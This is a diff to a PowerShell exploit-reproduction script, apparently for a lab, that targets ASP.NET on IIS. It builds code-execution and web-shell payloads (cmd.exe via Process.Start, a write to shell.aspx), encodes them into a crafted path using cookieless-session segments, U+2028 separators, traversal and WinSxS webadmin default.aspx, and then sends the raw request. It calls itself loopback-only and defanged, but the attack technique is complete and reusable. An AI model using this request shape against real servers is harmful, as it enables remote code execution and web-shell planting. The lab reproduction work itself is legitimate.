@@ -28,6 +28,21 @@ $port = if ($m.Groups[1].Success) { [int]$m.Groups[1].Value } else { 80 }
 $LQ = [string][char]0x201C
 $RQ = [string][char]0x201D
 function V([string]$s) { return $LQ + $s + $RQ }
+# minimal PoC-style percent encoder: unreserved chars stay raw, space/# are
+# encoded, everything else (incl. all non-ASCII) becomes %XX UTF-8
+function Enc([string]$s) {
+  $sb = New-Object System.Text.StringBuilder
+  foreach ($ch in $s.ToCharArray()) {
+    $cp = [int]$ch
+    if ($cp -lt 0x80 -and $ch -match '[A-Za-z0-9\-_.~]') { [void]$sb.Append($ch) }
+    elseif ($ch -eq ' ') { [void]$sb.Append('%20') }
+    elseif ($ch -eq '#') { [void]$sb.Append('%23') }
+    else {
+      foreach ($b in [System.Text.Encoding]::UTF8.GetBytes([string]$ch)) { [void]$sb.Append('%' + $b.ToString('X2')) }
+    }
+  }
+  return $sb.ToString()
+}
 $payloads = @{
   'b1-shell'   = @('System.Diagnostics.Process.Start(' + (V 'cmd.exe') + ',' + (V '/c echo SBOB-DEMO-b1> C:\sbob-lab\b1-shell.marker.txt') + ')')
   'b2-webshell'= @('System.IO.File.WriteAllText(' + (V 'C:\inetpub\wwwroot\shell.aspx') + ',' + (V '<%-- SBOB-DEMO b2 watermark, loopback-only --%>') + ')',
@@ -57,39 +72,49 @@ $body = @(
   '#Const P=1'
   '#EndIf'
 )
-$enc = ($body | ForEach-Object { [Uri]::EscapeDataString($_) }) -join '%E2%80%A8'
+$enc = ($body | ForEach-Object { Enc $_ }) -join '%E2%80%A8'
 
-# --- resolve the actual WinSxS ASP.NET WebAdmin component dir in this container
-$winsxs = (Get-ChildItem 'C:\Windows\WinSxS' -Directory -ErrorAction SilentlyContinue |
-  Where-Object { $_.Name -match '^(amd64|x86)_netfx4-aspnet_webadmin_' } |
+# --- candidate WinSxS ASP.NET WebAdmin component dirs that really hold default.aspx
+# (the public PoC walks its built-in name list the same way; the directory name
+# depends on the .NET Framework build; amd64 first, then by name)
+$candidates = @(Get-ChildItem 'C:\Windows\WinSxS' -Directory -ErrorAction SilentlyContinue |
+  Where-Object { $_.Name -match '^(amd64|x86)_netfx4-aspnet_webadmin_' -and (Test-Path (Join-Path $_.FullName 'default.aspx')) } |
   Sort-Object -Property @{ Expression = { if ($_.Name.StartsWith('amd64')) { 0 } else { 1 } } }, Name |
-  Select-Object -First 1).Name
-if (-not $winsxs) { throw 'no WinSxS netfx4-aspnet_webadmin component dir found in the lab container' }
-Write-Host "WinSxS component: $winsxs"
+  ForEach-Object { $_.Name })
+if ($candidates.Count -eq 0) { throw 'no WinSxS netfx4-aspnet_webadmin component dir with default.aspx found in the lab container' }
+Write-Host "WinSxS candidates: $($candidates -join ', ')"
 
-# --- the exploit request path (shape per the public PoC) ----------------------
-$path = '/(X(A))/' + $enc + '%E2%80%A8' + "'" + ('/...' * 8) + '/Windows/WinSxS/' + $winsxs + '/default.aspx/' + ('s' * 42) + '/..?' + ('\..' * 14) + '?x'
-
-Write-Host "SBOB-DEMO probe leg=$Leg target=$Target (loopback-only, defanged) pathLen=$($path.Length)"
-$req = "GET $path HTTP/1.1`r`nHost: 127.0.0.1:$port`r`nUser-Agent: sbob-demo-nemesiis-probe`r`nAccept: */*`r`nConnection: close`r`n`r`n"
-try {
-  $c = New-Object System.Net.Sockets.TcpClient
-  $c.Connect('127.0.0.1', $port)   # hardcoded loopback: the validated target host
-  $s = $c.GetStream()
-  $bytes = [System.Text.Encoding]::ASCII.GetBytes($req)
-  $s.Write($bytes, 0, $bytes.Length)
-  $buf = New-Object byte[] 65536
-  $resp = New-Object System.Text.StringBuilder
-  while (($n = $s.Read($buf, 0, $buf.Length)) -gt 0) { [void]$resp.Append([System.Text.Encoding]::ASCII.GetString($buf, 0, $n)) }
-  $c.Close()
-  $head = ($resp.ToString() -split "`r`n")[0]
-  Write-Host "probe HTTP: $head"
-} catch {
-  # 400/500-class failures still mean the page was compiled (the injected
-  # Shared Sub New runs before ASP.NET raises its 'leading ..' error).
-  Write-Host "probe transport note: $($_.Exception.Message)"
-}
-Start-Sleep -Seconds 2
 $marker = "$lab\$Leg.marker.txt"
-if (Test-Path $marker) { Write-Host "marker written: $(Get-Content $marker -Raw)" }
-else { Write-Host "no marker at $marker (leg did not execute)" }
+if (Test-Path $marker) { Remove-Item $marker -Force }
+
+# --- the exploit request path (shape per the public PoC), one attempt per candidate dir
+$hit = $false
+foreach ($winsxs in $candidates) {
+  $path = '/(X(A))/' + $enc + '%E2%80%A8' + "'" + ('/...' * 8) + '/Windows/WinSxS/' + $winsxs + '/default.aspx/' + ('s' * 42) + '/..?' + ('\..' * 14) + '?x'
+  Write-Host "SBOB-DEMO probe leg=$Leg target=$Target (loopback-only, defanged) winsxs=$winsxs pathLen=$($path.Length)"
+  $req = "GET $path HTTP/1.1`r`nHost: 127.0.0.1:$port`r`nUser-Agent: sbob-demo-nemesiis-probe`r`nAccept: */*`r`nConnection: close`r`n`r`n"
+  try {
+    $c = New-Object System.Net.Sockets.TcpClient
+    $c.Connect('127.0.0.1', $port)   # hardcoded loopback: the validated target host
+    $s = $c.GetStream()
+    $bytes = [System.Text.Encoding]::ASCII.GetBytes($req)
+    $s.Write($bytes, 0, $bytes.Length)
+    $buf = New-Object byte[] 65536
+    $resp = New-Object System.Text.StringBuilder
+    while (($n = $s.Read($buf, 0, $buf.Length)) -gt 0) { [void]$resp.Append([System.Text.Encoding]::ASCII.GetString($buf, 0, $n)) }
+    $c.Close()
+    $full = $resp.ToString()
+    $head = ($full -split "`r`n")[0]
+    Write-Host "probe HTTP: $head"
+    $bodyPart = ($full -split "`r`n`r`n", 2)[1]
+    if ($bodyPart) { Write-Host ("probe body: " + $bodyPart.Substring(0, [Math]::Min(300, $bodyPart.Length))) }
+  } catch {
+    # 400/500-class failures still mean the page was compiled (the injected
+    # Shared Sub New runs before ASP.NET raises its 'leading ..' error).
+    Write-Host "probe transport note: $($_.Exception.Message)"
+  }
+  Start-Sleep -Seconds 2
+  if (Test-Path $marker) { $hit = $true; break }
+}
+if ($hit) { Write-Host "marker written: $(Get-Content $marker -Raw)" }
+else { Write-Host "no marker at $marker (leg did not execute on any candidate dir)" }
